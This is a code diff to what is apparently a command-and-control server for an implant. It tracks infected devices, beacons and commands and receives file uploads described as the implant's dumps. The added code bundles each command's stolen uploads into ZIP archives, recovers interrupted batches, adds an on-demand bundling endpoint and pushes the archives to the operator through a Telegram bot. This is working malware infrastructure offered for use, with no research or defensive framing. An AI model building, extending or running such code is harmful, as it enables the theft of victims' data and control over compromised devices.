@@ -449,7 +449,7 @@ async def file_upload(request: Request, p: str = Query(default="")):
         store.log("warn", "empty upload rejected")
         return JSONResponse({"status": "error", "reason": "empty"}, status_code=400)
 
-    command_id = _match_command(device_key, filename)
+    command_id = store.match_command(device_key, filename)
     meta = store.store_artifact(device_key, filename, body, content_type, command_id)
 
     # Ensure the device row exists even for an upload that arrived first.
@@ -462,6 +462,8 @@ async def file_upload(request: Request, p: str = Query(default="")):
         f" kind={meta['kind']} size={meta['size_bytes']}"
         + (f" cmd={command_id}" if command_id else ""),
     )
+    if command_id is not None:
+        _schedule_bundle(command_id)
     return JSONResponse({"status": "ok", "id": meta["id"]})
 
 
@@ -487,15 +489,134 @@ def _guess_name(body: bytes, content_type: str) -> str:
     return f"upload.{ext}"
 
 
-def _match_command(device_key: str, filename: str) -> Optional[int]:
-    """Attach an upload to the command that most likely produced it."""
-    with store.db() as conn:
-        row = conn.execute(
-            "SELECT id, command FROM commands WHERE device_key = ?"
-            " AND status = 'sent' ORDER BY id DESC LIMIT 1",
-            (device_key,),
-        ).fetchone()
-    return int(row["id"]) if row else None
+# ---------------------------------------------------------------------------
+# Automatic bundles
+# ---------------------------------------------------------------------------
+# The implant uploads a dump as many separate files with no end marker, so a
+# ZIP is built once the uploads of one command have been quiet for a while.
+# The sweeper recovers batches whose timer died with a previous process, and
+# the endpoint lets the operator build one on demand.
+
+BUNDLE_QUIET_SECONDS = int(os.environ.get("VEXR_BUNDLE_QUIET_SECONDS", "120"))
+BUNDLE_PART_BYTES = int(
+    float(os.environ.get("VEXR_BUNDLE_PART_MB", "40")) * 1024 * 1024
+)
+BUNDLE_LOOKBACK_HOURS = int(os.environ.get("VEXR_BUNDLE_LOOKBACK_HOURS", "6"))
+
+_bundle_timers: dict[int, asyncio.Event] = {}
+_bundle_locks: dict[int, asyncio.Lock] = {}
+_sweeper_task: Optional[asyncio.Task[None]] = None
+
+
+def _schedule_bundle(command_id: int) -> None:
+    """(Re)start the quiet-window timer for a command."""
+    event = _bundle_timers.get(command_id)
+    if event is not None:
+        event.set()  # a new upload: restart the window
+        return
+    event = asyncio.Event()
+    _bundle_timers[command_id] = event
+    asyncio.create_task(_bundle_when_quiet(command_id, event), name=f"bundle-{command_id}")
+
+
+async def _bundle_when_quiet(command_id: int, event: asyncio.Event) -> None:
+    try:
+        while True:
+            try:
+                await asyncio.wait_for(event.wait(), timeout=BUNDLE_QUIET_SECONDS)
+            except asyncio.TimeoutError:
+                break
+            event.clear()
+        await _bundle_and_deliver(command_id)
+    except asyncio.CancelledError:
+        raise
+    except Exception as exc:  # noqa: BLE001 - report, never crash the loop silently
+        store.log(
+            "error", f"bundle cmd={command_id} failed · {exc.__class__.__name__}: {exc}"
+        )
+    finally:
+        if _bundle_timers.get(command_id) is event:
+            _bundle_timers.pop(command_id, None)
+
+
+async def _bundle_and_deliver(command_id: int) -> list[dict[str, Any]]:
+    """Build the ZIP(s) for a command, then push them to the operator."""
+    lock = _bundle_locks.setdefault(command_id, asyncio.Lock())
+    async with lock:
+        archives = await asyncio.to_thread(
+            store.bundle_command, command_id, BUNDLE_PART_BYTES
+        )
+    if not archives:
+        return []
+    store.log(
+        "info",
+        f"bundle created cmd={command_id} parts={len(archives)}"
+        f" files={archives[0].get('bundled_files', 0)}",
+    )
+    for meta in archives:
+        await _deliver_bundle(meta)
+    return archives
+
+
+async def _deliver_bundle(meta: dict[str, Any]) -> None:
+    """Send a finished ZIP through the Telegram bot when it is running."""
+    if os.environ.get("TELEGRAM_BOT", "1") == "0":
+        return
+    path = store.artifact_path(str(meta.get("stored_name")))
+    if path is None:
+        return
+    try:
+        import bot as telegram_bot
+    except Exception:  # noqa: BLE001 - delivery is best effort
+        return
+    caption = (
+        f"📦 بستهٔ کامل دامپ\n"
+        f"{meta.get('bundled_files', 0)} فایل · "
+        f"{telegram_bot.size(meta.get('size_bytes'))}"
+    )
+    if not await telegram_bot.deliver_archive(path, caption):
+        store.log(
+            "warn",
+            f"bundle id={meta.get('id')} stored but not delivered to Telegram",
+        )
+
+
+async def _bundle_sweeper() -> None:
+    """Recover batches whose quiet timer died with a previous process."""
+    while True:
+        await asyncio.sleep(60)
+        try:
+            ready = await asyncio.to_thread(
+                store.commands_awaiting_bundle,
+                BUNDLE_QUIET_SECONDS,
+                BUNDLE_LOOKBACK_HOURS,
+            )
+            for command_id in ready:
+                if command_id in _bundle_timers:
+                    continue  # a live timer is already on it
+                await _bundle_and_deliver(command_id)
+        except asyncio.CancelledError:
+            raise
+        except Exception as exc:  # noqa: BLE001 - the sweeper must keep running
+            store.log("error", f"bundle sweeper · {exc.__class__.__name__}: {exc}")
+
+
+@app.on_event("startup")
+async def _start_bundle_sweeper() -> None:
+    global _sweeper_task
+    _sweeper_task = asyncio.create_task(_bundle_sweeper(), name="bundle-sweeper")
+
+
+@app.on_event("shutdown")
+async def _stop_bundle_sweeper() -> None:
+    global _sweeper_task
+    if _sweeper_task is not None:
+        _sweeper_task.cancel()
+        try:
+            await _sweeper_task
+        except asyncio.CancelledError:
+            pass
+        _sweeper_task = None
 
 
 # ---------------------------------------------------------------------------
@@ -535,14 +656,26 @@ def api_device(device_key: str):
     }
 
 
+@app.post("/api/devices/{device_key}/bundle")
+async def api_bundle_device(device_key: str):
+    """Package the device's latest dump on demand (the bot's 📦 button)."""
+    command_id = store.latest_command_with_artifacts(device_key)
+    if command_id is None:
+        return {"archives": [], "detail": "nothing to bundle"}
+    archives = await _bundle_and_deliver(command_id)
+    return {"archives": archives, "command_id": command_id}
+
+
 @app.get("/api/beacons")
 def api_beacons(limit: int = 100, device_key: Optional[str] = None):
     return {"beacons": store.list_beacons(limit, device_key)}
 
 
 @app.get("/api/artifacts")
-def api_artifacts(limit: int = 100, device_key: Optional[str] = None):
-    return {"artifacts": store.list_artifacts(limit, device_key)}
+def api_artifacts(
+    limit: int = 100, device_key: Optional[str] = None, kind: Optional[str] = None
+):
+    return {"artifacts": store.list_artifacts(limit, device_key, kind)}
 
 
 @app.get("/api/commands")
